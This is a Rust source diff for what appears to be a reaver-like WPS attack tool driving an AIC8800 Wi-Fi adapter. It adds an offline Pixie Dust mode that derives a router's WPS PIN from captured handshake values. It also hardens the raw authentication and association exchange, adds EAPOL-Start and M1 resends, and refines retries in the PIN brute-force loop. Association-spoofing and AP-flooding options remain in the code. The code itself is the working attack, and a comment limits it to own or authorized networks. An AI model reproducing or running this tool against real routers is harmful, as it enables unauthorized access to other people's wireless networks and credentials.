@@ -359,6 +359,23 @@ fn build_wps_assoc_req_ie_enrollee() -> Vec<u8> {
     ie
 }
 
+/// Knob opt-in del IE WPS de AssocReq: por defecto el IE completo (asocia OTA
+/// en los APs medidos); con `AIC_WPS_IE_STD=1` (o flag) el minimo estandar
+/// de hostap (Version 0x104A + RequestType 0x103A + VendorExt). Se deja
+/// opt-in porque en sagemcomDEF0 el minimo rompio la asociacion.
+fn wps_assoc_ie_std_requested() -> bool {
+    std::env::var("AIC_WPS_IE_STD").map(|v| v != "0").unwrap_or(false)
+        || std::path::Path::new(r"C:\Users\Public\aic_wps_ie_std.flag").exists()
+}
+
+fn select_wps_assoc_ie(std: bool, sta: [u8; 6]) -> Vec<u8> {
+    if std {
+        build_wps_assoc_req_ie_enrollee()
+    } else {
+        build_wps_assoc_req_ie_full(sta)
+    }
+}
+
 /// Acepta un IE completo (`DD len 00 50 F2 04 ...`) o solo su payload y
 /// devuelve el payload sin cabeceras IE (evita el doble `DD len` historico).
 fn wps_ie_payload(mut ie: &[u8]) -> &[u8] {
@@ -413,11 +430,6 @@ fn build_aic_eapol_start(bssid: [u8; 6], sta: [u8; 6]) -> Vec<u8> {
 // EAPOL, como reaver. Solo redes propias/autorizadas; un intento.
 
 // Protocolo WPS (DH/KDF/TLV/M1) movido a wps_proto.rs (E0-46 F1); la sonda usa EnrolleeSession.
-
-/// Assoc request con IE WPS de enrollee (mismo camino que el probe).
-fn build_aic_assoc_req_wps(bssid: [u8; 6], sta: [u8; 6], ssid: &[u8], rsn: Option<&[u8]>) -> Vec<u8> {
-    build_aic_assoc_req_wps_ie(bssid, sta, ssid, rsn, &build_wps_assoc_req_ie_enrollee())
-}
 
 /// Trama 802.11 data ToDS + SNAP + 802.1X alrededor de un cuerpo EAP.
 fn build_aic_eap_frame(bssid: [u8; 6], sta: [u8; 6], eap: &[u8]) -> Vec<u8> {
@@ -652,6 +664,19 @@ fn send_aic_data(h: &DeviceHandle<Context>, packet: &[u8], wait_cfm: bool)
 
 fn hex_str(b: &[u8]) -> String {
     b.iter().map(|x| format!("{x:02x}")).collect::<Vec<_>>().join("")
+}
+
+fn hex_exact(s: &str, n: usize) -> Option<Vec<u8>> {
+    let clean: String = s
+        .chars()
+        .filter(|c| !matches!(c, ':' | '-' | ' ' | '\t' | '\r' | '\n'))
+        .collect();
+    if clean.len() != n * 2 || !clean.chars().all(|c| c.is_ascii_hexdigit()) {
+        return None;
+    }
+    (0..n)
+        .map(|i| u8::from_str_radix(&clean[i * 2..i * 2 + 2], 16).ok())
+        .collect()
 }
 
 fn parse_cfg_cfm(buf: &[u8]) -> Option<(u16, Vec<u8>)> {
@@ -1522,6 +1547,9 @@ struct WpsLink {
     flood_ap: bool,
     /// PBC (Push Button): M1 anuncia DevPasswordID=PBC y se usa PIN 00000000.
     pbc: bool,
+    /// IE WPS del (Re)Association Request elegido en el setup (full, estandar
+    /// opt-in o override AIC_WPS_IE_FILE); se reutiliza en los refrescos.
+    assoc_ie: Vec<u8>,
     /// Clave privada DH reutilizada entre intentos (la sesion M1-M8 se
     /// regenera con nuevo nonce/UUID por PIN; el enlace asociado se conserva).
     privk: num_bigint::BigUint,
@@ -1640,14 +1668,16 @@ struct InconclusiveRetryResult {
 /// transitorios (registrador no listo, ventana EAP); tras max_retries
 /// reintentos sigue Inconclusive y el bucle aborta con el motivo anotado. Si
 /// un reintento da otro desenlace (credencial/PIN/bloqueo), se devuelve ese.
-fn retry_inconclusive<F>(attempt: &mut F, max_retries: u32) -> InconclusiveRetryResult
+fn retry_inconclusive<F, P>(attempt: &mut F, max_retries: u32, mut should_retry: P) -> InconclusiveRetryResult
 where
     F: FnMut(u32) -> (WpsAttemptReport, PinAttemptOutcome),
+    P: FnMut(&WpsAttemptReport, &PinAttemptOutcome) -> bool,
 {
     let (mut rep, mut outcome) = attempt(0);
     let mut retries = 0u64;
     while matches!(&outcome, PinAttemptOutcome::Inconclusive(_))
         && retries < max_retries as u64
+        && should_retry(&rep, &outcome)
     {
         retries += 1;
         let (r2, o2) = attempt(retries as u32);
@@ -1711,6 +1741,12 @@ fn wps_pin_attempt(
     let mut last_flood = Instant::now();
     let mut last_m1_resend = Instant::now();
     let mut last_assoc_spam = Instant::now();
+    // 1.0.134: en modo no-stale no se reenviaba EAPOL-Start tras los dos
+    // iniciales; si el AP está en HELD tras un M2D o ignora los primeros,
+    // el intento esperaba el timeout completo sin volver a preguntar. Se
+    // reenvía mientras no haya respuesta EAP (sin Identity/Start/M1).
+    let mut last_estart_resend = Instant::now();
+    let mut last_assoc_refresh = Instant::now();
     let mut identity_eid: u8 = 0;
     let mut start_eid: u8 = 0;
     let mut start_received = false;
@@ -1740,6 +1776,16 @@ fn wps_pin_attempt(
             rep.cancelled = true;
             break;
         }
+        // 1.0.134: mientras el AP no inicie EAP (sin Identity ni WSC_Start)
+        // se reenvía EAPOL-Start cada 1 s (modo no-stale). Cubre el HELD del
+        // registrador tras M2D y APs que ignoran los dos inicios iniciales.
+        if !link.stale && !rep.identity && !start_received && !rep.m1
+            && last_estart_resend.elapsed() >= Duration::from_millis(1000)
+        {
+            last_estart_resend = Instant::now();
+            let tx = send11w(&estart);
+            println!("AIC_WPS_PROBE estart_resend={}", tx);
+        }
         // M1 solo tras EAP-Request Expanded WSC_Start (hostap: WAIT_START).
         // En modo stale (sin Start) se mantiene el fallback diagnostico a 4 s.
         if !rep.m1 && (start_received || (link.stale && estart_at.elapsed() > Duration::from_secs(4))) {
@@ -1759,7 +1805,8 @@ fn wps_pin_attempt(
         }
         if link.assocspoof && link.stale && last_assoc_spam.elapsed() >= Duration::from_millis(20) {
             last_assoc_spam = Instant::now();
-            let f = build_aic_assoc_req_wps(bssid, sta, &link.ssid, link.rsn_ie.as_deref());
+            let f = build_aic_assoc_req_wps_ie(
+                bssid, sta, &link.ssid, link.rsn_ie.as_deref(), &link.assoc_ie);
             let _ = send11(&f);
         }
         if link.stale && !rep.m2 {
@@ -1774,6 +1821,29 @@ fn wps_pin_attempt(
                 last_estart2 = Instant::now();
                 let f = build_aic_eapol_start(bssid, sta);
                 let _ = send11(&f);
+            }
+        }
+        if !link.stale {
+            // 1.0.135: si el AP no inicia EAP (sin Identity/Start/M1) se
+            // refresca el AssocReq con IE WPS cada 3 s: la vif monitor no
+            // ACKea Auth/AssocResp y un re-Assoc puede re-disparar el WPS del AP.
+            if !rep.identity && !start_received && !rep.m1
+                && last_assoc_refresh.elapsed() >= Duration::from_secs(3)
+            {
+                last_assoc_refresh = Instant::now();
+                let f = build_aic_assoc_req_wps_ie(
+                    bssid, sta, &link.ssid, link.rsn_ie.as_deref(), &link.assoc_ie);
+                let tx = send11(&f);
+                println!("AIC_WPS_PROBE assoc_refresh={}", tx);
+            }
+            // 1.0.135: M1 reenviado cada 2 s en modo no-stale si el AP no
+            // responde M2 (perdida OTA o registrador que aun no contesto).
+            if rep.m1 && !rep.m2 && last_m1_resend.elapsed() >= Duration::from_secs(2) {
+                last_m1_resend = Instant::now();
+                let eap = build_eap_wfa(2, m1_id_used, 0x04, &m1_bytes);
+                let frame = build_aic_eap_frame(bssid, sta, &eap);
+                let tx = send11w(&frame);
+                println!("AIC_WPS_PROBE m1_resend tx={}", tx);
             }
         }
         if link.flood_ap && !rep.identity && !rep.m2 && last_flood.elapsed() >= Duration::from_millis(20) {
@@ -1820,10 +1890,10 @@ fn wps_pin_attempt(
                     if rep.cfg_error.is_none() {
                         rep.cfg_error = Some(CFG_DEV_PWD_AUTH_FAILURE);
                     }
-                    break;
+                    return rep;
                 }
                 rep.inconclusive = Some("EAP failure antes de M3".to_string());
-                break;
+                return rep;
             }
             if code == 3 {
                 rep.eap_success = true;
@@ -1962,7 +2032,7 @@ fn wps_pin_attempt(
                     Some(c) => rep.inconclusive = Some(format!("NACK config_error={c}")),
                     None => rep.inconclusive = Some("NACK sin ConfigError".to_string()),
                 }
-                break;
+                return rep;
             }
             let mtype = wps_attr_get(&tlvs, 0x1022).and_then(|v| v.first().copied()).unwrap_or(0);
             if mtype == MSG_M2D {
@@ -1973,7 +2043,7 @@ fn wps_pin_attempt(
                 println!("AIC_WPS_PROBE m2d cfg_error={:?} (registrador no listo / credencial no disponible)", c);
                 rep.inconclusive = Some(format!("M2D config_error={:?}", c));
                 // M2D no prueba el PIN: se reporta inconcluso y se para este intento.
-                break;
+                return rep;
             }
             if mtype == MSG_M2 {
                 rep.m2 = true;
@@ -2968,6 +3038,41 @@ fn main() {
         if pair_client { break; }
         } // 1.0.108: fin del bucle de candidatos (hasta 3; para al lograr M1+M2)
     }
+    // E0-46 F5: Pixie offline (M1/M2/M3/M5/M7 + AuthKey/E-S1/E-S2). No usa el
+    // AIC ni transmite: deriva el PIN de una captura con pixiewps-equivalent.
+    // args: aic_fw.exe pixie <pke> <pkr> <ehash1> <ehash2> <authkey> <es1> <es2>
+    //       (hex, con :/-/espacios permitidos). Salida PIXIE_PIN=<8 dígitos>
+    //       o PIXIE_NONE=no_match.
+    if md == "pixie" {
+        let a: Vec<String> = std::env::args().skip(2).collect();
+        let get = |i: usize, n: usize| -> Option<Vec<u8>> {
+            a.get(i).and_then(|s| hex_exact(s, n))
+        };
+        let (Some(pke), Some(pkr), Some(h1), Some(h2), Some(auth), Some(es1), Some(es2)) = (
+            get(0, 192),
+            get(1, 192),
+            get(2, 32),
+            get(3, 32),
+            get(4, 32),
+            get(5, 16),
+            get(6, 16),
+        ) else {
+            println!("PIXIE_NONE=usage pixie <pke> <pkr> <ehash1> <ehash2> <authkey> <es1> <es2>");
+            return;
+        };
+        let pke: [u8; 192] = pke.try_into().unwrap();
+        let pkr: [u8; 192] = pkr.try_into().unwrap();
+        let h1: [u8; 32] = h1.try_into().unwrap();
+        let h2: [u8; 32] = h2.try_into().unwrap();
+        let auth: [u8; 32] = auth.try_into().unwrap();
+        let es1: [u8; 16] = es1.try_into().unwrap();
+        let es2: [u8; 16] = es2.try_into().unwrap();
+        match wps_proto::pixie_recover_pin(&auth, &pke, &pkr, &h1, &h2, &es1, &es2) {
+            Some(pin) => println!("PIXIE_PIN={}", String::from_utf8_lossy(&pin)),
+            None => println!("PIXIE_NONE=no_match"),
+        }
+        return;
+    }
     // E0-46 F3/F4: WPS enrollee PIN nativo (AIC8800D80, sin Npcap).
     // args: aic_wps_probe <BSSID> <freq> <ssid_hex> <pin8|auto|auto:P1:P2>
     //       [max_attempts] [delay_ms] [step_timeout_ms]
@@ -3114,6 +3219,7 @@ fn main() {
         //    El vif monitor no ACKea y el AP descarta AssocReq en silencio.
         //    SM_CONNECT usa ACKs de hardware y control-port host para EAPOL.
         let mut assoc_status: Option<u16>;
+        let mut assoc_ie_link: Vec<u8> = Vec::new();
         let sta_vif = if stale && !assocspoof {
             println!("AIC_WPS_PROBE modo stale: salta SM_CONNECT (STA ya asociada por vendor)");
             assoc_status = Some(0);
@@ -3228,11 +3334,10 @@ fn main() {
             ie_buf.push(48u8);
             ie_buf.push(rsn.len().min(255) as u8);
             ie_buf.extend_from_slice(&rsn[..rsn.len().min(255)]);
-            // WPS IE de (Re)Association Request: DD len 00 50 F2 04 + Version +
-            // Request Type (enrollee), como hostap/reaver. Antes se construia sin
-            // Version/Request Type y `build_aic_assoc_req_wps_ie` le anteponia
-            // otro DD len (IE malformado -> el AP lo ignoraba y no iniciaba WSC).
-            let wps_ie = build_wps_assoc_req_ie_full(sta);
+            // WPS IE de (Re)Association Request: por defecto el IE completo que
+            // asocia OTA en los APs medidos; `AIC_WPS_IE_STD=1` usa el minimo
+            // estandar de hostap (Version 0x104A + RequestType 0x103A, opt-in).
+            let wps_ie = select_wps_assoc_ie(wps_assoc_ie_std_requested(), sta);
             ie_buf.extend_from_slice(&wps_ie);
             let ie_len = ie_buf.len().min(256) as u16;
             ie_buf.truncate(256);
@@ -3245,53 +3350,63 @@ fn main() {
             };
             println!("AIC_WPS_PROBE wps_ie_use={}B hex={}", wps_ie_use.len(),
                 wps_ie_use.iter().map(|b| format!("{b:02x}")).collect::<String>());
+            assoc_ie_link = wps_ie_use.clone();
 
             // D-04 cont.176-179: SM_CONNECT devuelve IND status=1 y no emite Auth en aire.
             // Camino probado (cont.176): vif monitor + TXU_CNTRL_MGMT + auth/assoc raw.
             let _ = set_monitor_channel(&h, &mut buf, freq);
             println!("AIC_WPS_PROBE raw_assoc tx_vif={} sta={} bssid={}", sta_vif, mac_str(&sta), mac_str(&bssid));
 
-            // Auth (Open System) raw
+            // Auth (Open System) + AssocReq raw, hasta 3 intentos si no asocia:
+            // la vif monitor no ACKea Auth/AssocResp y el AP puede no completar
+            // el estado al primer intercambio.
             let mgmt_status = wps_tx_status(freq, false, true);
-            let auth = build_aic_mgmt_frame(0x00B0, bssid, sta, bssid, &[0, 0, 1, 0, 0, 0]);
-            let auth_pkt = build_aic_data_packet(&auth, sta_vif, 0xFF, mgmt_status, TXU_CNTRL_MGMT);
-            let _ = send_aic_data(&h, &auth_pkt, false);
-            let mut auth_resp_n: u32 = 0;
-            let mut mgmt_to_us: u32 = 0;
-            let dl_auth = Instant::now() + Duration::from_secs(2);
-            while Instant::now() < dl_auth {
-                let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(200)) { Ok(n) => n, Err(_) => continue };
-                for (rf, _) in rx_frames(&db, n) {
-                    let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
-                    if ft == 0 && rf.a1 == sta { mgmt_to_us += 1; if st == 11 { auth_resp_n += 1; } }
-                }
-            }
-            println!("AIC_WPS_PROBE raw_auth auth_resp={} mgmt_to_us={}", auth_resp_n, mgmt_to_us);
-
-            // AssocReq plain+RSN+WPS (cont.194: el AP responde EAP-WSC solo si la
-            // Assoc lleva el IE WPS junto al RSN; cont.182 sin RSN rechazaba 12).
-            let assoc_req = build_aic_assoc_req_wps_ie(bssid, sta, &ssid_bytes, rsn_ie.as_deref(), &wps_ie_use);
-            let assoc_pkt = build_aic_data_packet(&assoc_req, sta_vif, 0xFF, mgmt_status, TXU_CNTRL_MGMT);
-            let _ = send_aic_data(&h, &assoc_pkt, false);
             let mut assoc_ok = false;
-            let mut assoc_status_code: Option<u16> = None;
-            let mut assoc_resp_n: u32 = 0;
-            let dl_assoc = Instant::now() + Duration::from_secs(5);
-            while Instant::now() < dl_assoc {
-                let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(200)) { Ok(n) => n, Err(_) => continue };
-                for (rf, f) in rx_frames(&db, n) {
-                    let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
-                    if ft == 0 && rf.a1 == sta && st == 1 {
-                        assoc_resp_n += 1;
-                        let fixed = 24usize;
-                        if f.len() >= fixed + 6 {
-                            assoc_status_code = Some(u16::from_le_bytes([f[fixed+2], f[fixed+3]]));
-                            if assoc_status_code == Some(0) { assoc_ok = true; }
-                        } else { assoc_ok = true; }
+            for assoc_try in 1..=3u8 {
+                let auth = build_aic_mgmt_frame(0x00B0, bssid, sta, bssid, &[0, 0, 1, 0, 0, 0]);
+                let auth_pkt = build_aic_data_packet(&auth, sta_vif, 0xFF, mgmt_status, TXU_CNTRL_MGMT);
+                let _ = send_aic_data(&h, &auth_pkt, false);
+                let mut auth_resp_n: u32 = 0;
+                let mut mgmt_to_us: u32 = 0;
+                let dl_auth = Instant::now() + Duration::from_secs(2);
+                while Instant::now() < dl_auth {
+                    let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(200)) { Ok(n) => n, Err(_) => continue };
+                    for (rf, _) in rx_frames(&db, n) {
+                        let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
+                        if ft == 0 && rf.a1 == sta { mgmt_to_us += 1; if st == 11 { auth_resp_n += 1; } }
                     }
                 }
+                println!("AIC_WPS_PROBE raw_auth try={} auth_resp={} mgmt_to_us={}", assoc_try, auth_resp_n, mgmt_to_us);
+
+                // AssocReq plain+RSN+WPS (cont.194: el AP responde EAP-WSC solo si la
+                // Assoc lleva el IE WPS junto al RSN; cont.182 sin RSN rechazaba 12).
+                let assoc_req = build_aic_assoc_req_wps_ie(bssid, sta, &ssid_bytes, rsn_ie.as_deref(), &wps_ie_use);
+                let assoc_pkt = build_aic_data_packet(&assoc_req, sta_vif, 0xFF, mgmt_status, TXU_CNTRL_MGMT);
+                let _ = send_aic_data(&h, &assoc_pkt, false);
+                assoc_ok = false;
+                let mut assoc_status_code: Option<u16> = None;
+                let mut assoc_resp_n: u32 = 0;
+                let dl_assoc = Instant::now() + Duration::from_secs(5);
+                while Instant::now() < dl_assoc {
+                    let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(200)) { Ok(n) => n, Err(_) => continue };
+                    for (rf, f) in rx_frames(&db, n) {
+                        let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
+                        if ft == 0 && rf.a1 == sta && st == 1 {
+                            assoc_resp_n += 1;
+                            let fixed = 24usize;
+                            if f.len() >= fixed + 6 {
+                                assoc_status_code = Some(u16::from_le_bytes([f[fixed+2], f[fixed+3]]));
+                                if assoc_status_code == Some(0) { assoc_ok = true; }
+                            } else { assoc_ok = true; }
+                        }
+                    }
+                }
+                println!("AIC_WPS_PROBE raw_assoc try={} assoc_ok={} status_code={:?} assoc_resp={}", assoc_try, assoc_ok, assoc_status_code, assoc_resp_n);
+                if assoc_ok { break; }
+                if assoc_try < 3 {
+                    std::thread::sleep(Duration::from_millis(300));
+                }
             }
-            println!("AIC_WPS_PROBE raw_assoc assoc_ok={} status_code={:?} assoc_resp={}", assoc_ok, assoc_status_code, assoc_resp_n);
             // SM_CONNECT en vif STA para crear estado firmware (staid) para TX data.
             // El MLME puede fallar en aire (IND status=1) pero CFM=0 crea estado interno.
             {
@@ -3362,6 +3477,7 @@ fn main() {
             assocspoof,
             flood_ap,
             pbc: pbc_mode,
+            assoc_ie: assoc_ie_link.clone(),
             privk,
         };
 
@@ -3391,6 +3507,8 @@ fn main() {
                 let stop = PinScheduler::run_pin_loop(&mut sched, max_attempts, |pin| {
                     let first_pin = attempted == 0;
                     attempted += 1;
+                    // No reintentar cuando el AP no inicio EAP (sin Identity/M1/M2D/EAP-fail):
+                    // los resends internos ya cubrieron la ventana; repetir quema timeout por PIN.
                     let r = retry_inconclusive(&mut |retry| {
                         if (!first_pin || retry > 0) && delay_ms > 0 {
                             std::thread::sleep(Duration::from_millis(delay_ms));
@@ -3462,7 +3580,9 @@ fn main() {
                             }
                         }
                         (rep, outcome)
-                    }, inconclusive_retries);
+                    }, inconclusive_retries, |rep, _outcome| {
+                        rep.identity || rep.m1 || rep.m2 || rep.eap_fail || rep.cfg_error.is_some()
+                    });
                     final_rep = Some(r.rep);
                     r.outcome
                 });
@@ -4861,7 +4981,7 @@ fn main() {
 
 #[cfg(test)]
 mod tests {
-    use super::{WpsAttemptReport, PinAttemptOutcome, CFG_DEV_PWD_AUTH_FAILURE, retry_inconclusive, build_wps_assoc_req_ie_full};
+    use super::{WpsAttemptReport, PinAttemptOutcome, CFG_DEV_PWD_AUTH_FAILURE, retry_inconclusive, build_wps_assoc_req_ie_full, select_wps_assoc_ie};
     use super::{
         build_msg, build_monitor_params, build_me_config_params, build_me_chan_config_params,
         build_txpwr_lvl_v3_params, build_start_params, build_coex_params,
@@ -5506,6 +5626,20 @@ mod tests {
     }
 
     #[test]
+    fn wps_select_assoc_ie_default_full_vs_std_opt_in() {
+        // 1.0.135: por defecto IE completo (asocia OTA); el minimo estandar
+        // (Version 0x104A + RequestType 0x103A) solo con AIC_WPS_IE_STD/flag.
+        let sta = [0x00, 0x1d, 0x43, 0x10, 0x0e, 0x69];
+        let full = select_wps_assoc_ie(false, sta);
+        let std = select_wps_assoc_ie(true, sta);
+        assert_eq!(full, build_wps_assoc_req_ie_full(sta));
+        assert_eq!(std, build_wps_assoc_req_ie_enrollee());
+        assert!(!full.windows(2).any(|w| w == [0x10, 0x4a]));
+        assert!(std.windows(2).any(|w| w == [0x10, 0x4a]));
+        assert!(std.windows(2).any(|w| w == [0x10, 0x3a]));
+    }
+
+    #[test]
     fn assoc_req_contains_single_valid_wps_ie() {
         let bssid = [0xd8, 0xa7, 0x56, 0x31, 0xbf, 0x13];
         let sta = [0x00, 0x1d, 0x43, 0x10, 0x0e, 0x69];
@@ -5592,7 +5726,7 @@ mod tests {
             };
             (rep, outcome)
         };
-        let r = retry_inconclusive(&mut attempt, 3);
+        let r = retry_inconclusive(&mut attempt, 3, |_, _| true);
         assert_eq!(r.retries, 1);
         assert!(matches!(r.outcome, PinAttemptOutcome::Locked(15)));
     }
@@ -5610,7 +5744,7 @@ mod tests {
             let outcome = rep.outcome();
             (rep, outcome)
         };
-        let r = retry_inconclusive(&mut attempt, 2);
+        let r = retry_inconclusive(&mut attempt, 2, |_, _| true);
         assert_eq!(r.retries, 2);
         assert!(matches!(&r.outcome, PinAttemptOutcome::Inconclusive(r) if r.contains("tras 2 reintentos")));
     }
@@ -5632,7 +5766,7 @@ mod tests {
             };
             (rep, outcome)
         };
-        let r = retry_inconclusive(&mut attempt, 3);
+        let r = retry_inconclusive(&mut attempt, 3, |_, _| true);
         assert_eq!(r.retries, 1);
         assert!(matches!(r.outcome, PinAttemptOutcome::Locked(15)));
     }
@@ -5642,7 +5776,7 @@ mod tests {
         let mut attempt = |_retry: u32| {
             (WpsAttemptReport::default(), PinAttemptOutcome::Locked(15))
         };
-        let r = retry_inconclusive(&mut attempt, 3);
+        let r = retry_inconclusive(&mut attempt, 3, |_, _| true);
         assert_eq!(r.retries, 0);
         assert!(matches!(r.outcome, PinAttemptOutcome::Locked(15)));
     }
